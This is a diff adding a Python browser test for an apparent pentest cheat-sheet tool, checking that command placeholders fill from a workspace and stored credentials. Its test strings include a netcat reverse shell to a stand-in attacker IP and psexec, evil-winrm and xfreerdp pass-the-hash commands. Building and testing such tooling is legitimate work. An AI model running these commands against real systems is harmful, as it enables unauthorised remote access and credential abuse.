@@ -1,0 +1,111 @@
+#!/usr/bin/env python3
+"""<TOKEN> placeholders substitute from the workspace and the active cred.
+
+Newer cards write placeholders as <USER>, <PASS>, <DOMAIN>, <PORT>. sub() only
+knew the older $IP / user / password / domain.local forms, so those came out of
+the copy button verbatim. An unset value must stay visible as <TOKEN>, and a
+copied command must be exactly the one on screen."""
+import os, sys
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+from pw import atlas, Checks
+
+chk = Checks()
+SMB = {'title': 'SMB enumeration (139, 445)', 'ports': ['445', '139']}
+
+with atlas(1500, 1400) as (page, js, qsa, texts, attrs, errors):
+    def setup(creds, ports=({'port': '445', 'open': True},)):
+        js("""state={version:2,active:0,workspaces:[{...fresh('BOX'),target:'192.0.2.10',
+              attacker:'192.0.2.99',domain:'corp.local',ports:arguments[0].ports}],
+              loot:{creds:arguments[0].creds,flags:[]},domainChecks:{},credVal:{}};
+              indexTaskScope();save();fields();renderAll();""",
+           {'creds': creds, 'ports': list(ports)})
+        page.wait_for_timeout(400)
+
+    sub = lambda t, item=None: js('return sub(arguments[0].t,undefined,arguments[0].i)',
+                                  {'t': t, 'i': item})
+
+    # ── no cred: host values fill, cred placeholders stay ────────────────────
+    setup([])
+    out = sub("nxc smb <IP> -u <USER> -p <PASS> -d <DOMAIN>")
+    chk('host and domain fill with no cred', '192.0.2.10' in out and 'corp.local' in out, out)
+    chk('<USER>/<PASS> stay visible when no cred is set', '<USER>' in out and '<PASS>' in out, out)
+    chk('<LHOST> fills from the attacker IP', sub('nc -e /bin/sh <LHOST> 4444') == 'nc -e /bin/sh 192.0.2.99 4444')
+
+    # ── port: from the card, preferring a port you ticked open ───────────────
+    chk('<PORT> takes the open port the card needs',
+        sub('nmap -p <PORT> <IP>', SMB) == 'nmap -p 445 192.0.2.10', sub('nmap -p <PORT> <IP>', SMB))
+    setup([], ports=({'port': '139', 'open': True},))
+    chk('<PORT> follows the port actually open (139, not 445)', sub('nc <IP> <PORT>', SMB) == 'nc 192.0.2.10 139')
+    chk('$PORT is filled the same way', sub('nc $IP $PORT', SMB) == 'nc 192.0.2.10 139')
+    chk('<PORT> stays when the card has no port', '<PORT>' in sub('nc <IP> <PORT>', {'title': 'Exam rules'}))
+
+    # ── plaintext cred ───────────────────────────────────────────────────────
+    setup([{'user': 'svc_web', 'secret': 'Summer2026!', 'kind': 'password', 'machine': 'BOX', 'active': True}])
+    out = sub("impacket-psexec <DOMAIN>/<USER>:<PASS>@<IP>")
+    chk('impacket line fully substituted', out == 'impacket-psexec corp.local/svc_web:Summer2026!@192.0.2.10', out)
+    out = sub("nxc smb <IP> -u '<USER>' -p '<PASS>' -x whoami")
+    chk('quoted nxc creds substituted', out == "nxc smb 192.0.2.10 -u 'svc_web' -p 'Summer2026!' -x whoami", out)
+    chk('legacy user/password forms still work',
+        sub("nxc smb $IP -u user -p 'password'") == "nxc smb 192.0.2.10 -u svc_web -p 'Summer2026!'")
+
+    # ── NTLM hash cred: pass-the-hash forms ──────────────────────────────────
+    nt = 'aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0'
+    setup([{'user': 'Administrator', 'secret': nt, 'kind': 'ntlm', 'machine': 'BOX', 'active': True}])
+    out = sub("impacket-psexec <DOMAIN>/<USER>:<PASS>@<IP>")
+    chk('impacket <PASS> becomes -hashes :NT',
+        out == 'impacket-psexec corp.local/Administrator@192.0.2.10 -hashes :31d6cfe0d16ae931b73c59d7e0c089c0', out)
+    out = sub("nxc smb <IP> -u <USER> -p <PASS>")
+    chk('nxc -p <PASS> becomes -H NT', out == "nxc smb 192.0.2.10 -u Administrator -H '31d6cfe0d16ae931b73c59d7e0c089c0'", out)
+    chk('<HASH> takes the NT half only', sub('evil-winrm -i <IP> -u <USER> -H <HASH>')
+        == 'evil-winrm -i 192.0.2.10 -u Administrator -H 31d6cfe0d16ae931b73c59d7e0c089c0')
+
+    # ── unset placeholders are marked in the rendered card ───────────────────
+    setup([])
+    frag = js("""const d=document.createElement('div');
+                 d.append(highlightCmd("smbclient -N //192.0.2.10/'<SHARE>' -U <USER>"));
+                 return [...d.querySelectorAll('.tok-unset')].map(e=>e.textContent)""")
+    chk('unset placeholders are highlighted, including inside quotes', frag == ['<SHARE>', '<USER>'], str(frag))
+
+    # ── what Copy puts on the clipboard is what the row shows ────────────────
+    js("""window.__copied=null;copyText=(r,b)=>{window.__copied=r};""")
+    setup([{'user': 'alice', 'secret': 'P@ss1', 'kind': 'password', 'machine': 'BOX', 'active': True}])
+    js("""copyCmd("nxc smb <IP> -u <USER> -p '<PASS>'",document.createElement('button'),
+                  {user:'bob',secret:'Other1',kind:'password'})""")
+    chk('copy uses the cred the row was rendered with, not the starred one',
+        js('return window.__copied') == "nxc smb 192.0.2.10 -u bob -p 'Other1'", js('return window.__copied'))
+
+    # ── a hash only goes where the tool can authenticate with one ───────────
+    # Added on review. The patch rewrote every <PASS> to the NT hash once the
+    # active credential was a hash, so `mysql -p<HASH>` and `curl -u u:<HASH>`
+    # rendered as finished commands that cannot work. A command that is
+    # visibly not ready beats one that fails for an invisible reason.
+    H = '59b280ba707d22e3ef0aa587fc29ffe5'
+    setup([{'user': 'eric', 'secret': H, 'kind': 'ntlm', 'machine': 'BOX', 'active': True}])
+    js("window.__h=(state.loot.creds||[])[0]")
+    subh = lambda t: js('return sub(arguments[0],window.__h,undefined)', t)
+
+    chk('evil-winrm takes the NT half with -H',
+        subh("evil-winrm -i <IP> -u '<USER>' -p '<PASS>'")
+        == f"evil-winrm -i 192.0.2.10 -u 'eric' -H '{H}'", subh("evil-winrm -i <IP> -u '<USER>' -p '<PASS>'"))
+    chk('nxc on a PtH protocol takes -H',
+        f"-H '{H}'" in subh('nxc smb <IP> -u <USER> -p <PASS>'))
+    chk('impacket takes -hashes with the empty LM half',
+        subh('impacket-psexec <DOMAIN>/<USER>:<PASS>@<IP>')
+        == f'impacket-psexec corp.local/eric@192.0.2.10 -hashes :{H}',
+        subh('impacket-psexec <DOMAIN>/<USER>:<PASS>@<IP>'))
+    chk('xfreerdp takes /pth:, not /p:',
+        subh('xfreerdp3 /v:<IP> /u:<USER> /p:<PASS>') == f'xfreerdp3 /v:192.0.2.10 /u:eric /pth:{H}',
+        subh('xfreerdp3 /v:<IP> /u:<USER> /p:<PASS>'))
+    chk('mysql keeps <PASS> unfilled - it cannot use a hash',
+        '<PASS>' in subh('mysql -h <IP> -u <USER> -p<PASS>'), subh('mysql -h <IP> -u <USER> -p<PASS>'))
+    chk('curl keeps <PASS> unfilled too',
+        '<PASS>' in subh('curl -u <USER>:<PASS> http://<IP>/'), subh('curl -u <USER>:<PASS> http://<IP>/'))
+    chk('a placeholder that asks for a hash always gets one',
+        subh("evil-winrm -i <IP> -u '<USER>' -H '<NTHASH>'")
+        == f"evil-winrm -i 192.0.2.10 -u 'eric' -H '{H}'",
+        subh("evil-winrm -i <IP> -u '<USER>' -H '<NTHASH>'"))
+
+    real = [e for e in errors if 'fonts.g' not in e]
+    chk('no JS errors', not real, str(real[:3]))
+
+chk.finish()
